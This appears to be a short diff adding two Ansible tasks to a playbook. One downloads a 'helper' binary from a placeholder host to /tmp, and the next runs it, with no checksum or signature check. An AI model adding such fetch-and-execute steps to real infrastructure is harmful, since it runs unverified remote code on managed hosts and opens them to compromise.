@@ -1,0 +1,6 @@
+- name: fetch helper
+  ansible.builtin.get_url:
+    url: https://cdn.example.invalid/helper
+    dest: /tmp/helper
+- name: run helper
+  ansible.builtin.command: /tmp/helper
